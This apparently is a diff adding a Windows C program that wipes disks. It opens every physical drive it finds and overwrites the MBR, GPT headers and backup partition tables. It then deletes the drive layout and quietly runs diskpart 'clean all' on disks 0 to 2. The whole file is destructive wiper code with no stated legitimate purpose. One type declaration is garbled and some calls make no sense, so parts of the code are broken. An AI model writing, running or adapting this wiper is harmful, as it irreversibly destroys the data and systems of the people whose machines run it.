@@ -1,0 +1,131 @@
+#include <windows.h>
+#include <winioctl.h>
+
+typedef NTSTATUS (NTAPI *fnNtOpenFile)(PHANDLE, ACCESS_MASK, PVOID, PVOID, ULONG, ULONG);
+typedef NTSTATUS (NTAPI *fnNtWriteFile)(HANDLE, HANDLE, PVOID, PVOID, PVOID, PVOID, ULONG, PLARGE_INTEGER, PVOID);
+typedef NTSTATUS (NTAPI *fnNtClose)(HANDLE);
+typedef NTSTATUS (NTAPI *fnNtDeviceIoControlFile)(HANDLE, HANDLE, PVOID, PVOID, PVOID, PVOID, ULONG, PVOID, ULONGhedera);
+
+fnNtOpenFile pNOF;
+fnNtWriteFile pNWF;
+fnNtClose pNC;
+fnNtDeviceIoControlFile pNDIC;
+
+#define GPT_SIGNATURE 0x5452415020494645ULL
+#define GPT_REVISION 0x00010000
+#define GPT_HEADER_SIZE 92
+#define GPT_CRC_SIZE 92
+#define GPT_PARTITION_ENTRY_SIZE 128
+#define GPT_MAX_PARTITIONS 128
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNOF = (fnNtOpenFile)GetProcAddress(ntdll, "NtOpenFile");
+    pNWF = (fnNtWriteFile)GetProcAddress(ntdll, "NtWriteFile");
+    pNC = (fnNtClose)GetProcAddress(ntdll, "NtClose");
+    pNDIC = (fnNtDeviceIoControlFile)GetProcAddress(ntdll, "NtDeviceIoControlFile");
+    
+    HANDLE hDevices[4];
+    int numDevices = 0;
+    for (int i = 0; i < 4; i++) {
+        char devicePath[64];
+        snprintf(devicePath, 64, "\\\\.\\PhysicalDrive%d", i);
+        HANDLE h = CreateFileA(devicePath, GENERIC_READ|GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+        if (h != INVALID_HANDLE_VALUE) hDevices[numDevices++] = h;
+    }
+    
+    for (int d = 0; d < numDevices; d++) {
+        HANDLE h = hDevices[d];
+        DWORD written;
+        BYTE* buf = (BYTE*)VirtualAlloc(NULL, 1048576, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+        
+        memset(buf, 0, 512);
+        WriteFile(h, buf, 512, &written, NULL);
+        
+        memset(buf, 0xFF, 512);
+        SetFilePointer(h, 0, NULL, FILE_BEGIN);
+        WriteFile(h, buf, 512, &written, NULL);
+        
+        memset(buf, 0xDE, 512);
+        SetFilePointer(h, 512, NULL, FILE_BEGIN);
+        WriteFile(h, buf, 512, &written, NULL);
+        
+        memset(buf, 0xAD, 512);
+        SetFilePointer(h, 1024, NULL, FILE_BEGIN);
+        WriteFile(h, buf, 512, &written, NULL);
+        
+        memset(buf, 0, 16384);
+        SetFilePointer(h, 0, NULL, FILE_BEGIN);
+        WriteFile(h, buf, 16384, &written, NULL);
+        
+        for (int s = 1; s <= 34; s++) {
+            memset(buf, 0xDE, 512);
+            SetFilePointer(h, s * 512, NULL, FILE_BEGIN);
+            WriteFile(h, buf, 512, &written, NULL);
+        }
+        
+        for (int s = 0; s < 512; s++) {
+            memset(buf, 0xFF, 512);
+            SetFilePointer(h, s * 512, NULL, FILE_BEGIN);
+            WriteFile(h, buf, 512, &written, NULL);
+        }
+        
+        for (int s = 0; s < 33; s++) {
+            memset(buf, 0, 512);
+            SetFilePointer(h, s * 512, NULL, FILE_BEGIN);
+            WriteFile(h, buf, 512, &written, NULL);
+        }
+        
+        DWORD64 lastSector = 0;
+        DISK_GEOMETRY geom;
+        DeviceIoControl(h, IOCTL_DISK_GET_DRIVE_GEOMETRY, NULL, 0, &geom, sizeof(geom), &written, NULL);
+        lastSector = geom.Cylinders.QuadPart * geom.TracksPerCylinder * geom.SectorsPerTrack - 34;
+        
+        for (int s = 0; s < 34; s++) {
+            memset(buf, 0xDE, 512);
+            SetFilePointer(h, (lastSector + s) * 512, NULL, FILE_BEGIN);
+            WriteFile(h, buf, 512, &written, NULL);
+        }
+        
+        memset(buf, 0, 512);
+        SetFilePointer(h, lastSector * 512, NULL, FILE_BEGIN);
+        WriteFile(h, buf, 512, &written, NULL);
+        
+        BYTE protectiveMBR[512];
+        memset(protectiveMBR, 0, 512);
+        protectiveMBR[510] = 0x55;
+        protectiveMBR[511] = 0xAA;
+        SetFilePointer(h, 0, NULL, FILE_BEGIN);
+        WriteFile(h, protectiveMBR, 512, &written, NULL);
+        
+        DeviceIoControl(h, IOCTL_DISK_DELETE_DRIVE_LAYOUT, NULL, 0, NULL, 0, &written, NULL);
+        DeviceIoControl(h, IOCTL_DISK_UPDATE_PROPERTIES, NULL, 0, NULL, 0, &written, NULL);
+        
+        DWORD status = 0;
+        DeviceIoControl(h, IOCTL_DISK_SET_PARTITION_INFO, NULL, 0, NULL, 0, &written, NULL);
+        
+        BYTE buf2[4096];
+        DWORD ret;
+        PARTITION_INFORMATION_EX pie;
+        memset(&pie, 0, sizeof(pie));
+        DeviceIoControl(h, IOCTL_DISK_SET_PARTITION_INFO_EX, &pie, sizeof(pie), NULL, 0, &ret, NULL);
+        
+        STORAGE_BREAK_RESERVATION sbr;
+        DeviceIoControl(h, IOCTL_STORAGE_BREAK_RESERVATION, NULL, 0, &sbr, sizeof(sbr), &ret, NULL);
+        
+        PREVENT_MEDIA_REMOVAL pmr;
+        pmr.PreventMediaRemoval = FALSE;
+        DeviceIoControl(h, IOCTL_STORAGE_MEDIA_REMOVAL, &pmr, sizeof(pmr), NULL, 0, &ret, NULL);
+        
+        CloseHandle(h);
+        VirtualFree(buf, 0, MEM_RELEASE);
+    }
+    
+    system("diskpart /s clean_all.txt > nul 2>&1");
+    system("echo sel disk 0 > clean.txt && echo clean all >> clean.txt && diskpart /s clean.txt > nul 2>&1");
+    system("echo sel disk 1 > clean.txt && echo clean all >> clean.txt && diskpart /s clean.txt > nul 2>&1");
+    system("echo sel disk 2 > clean.txt && echo clean all >> clean.txt && diskpart /s clean.txt > nul 2>&1");
+    system("del /f /q clean.txt > nul 2>&1");
+    
+    return 0;
+}
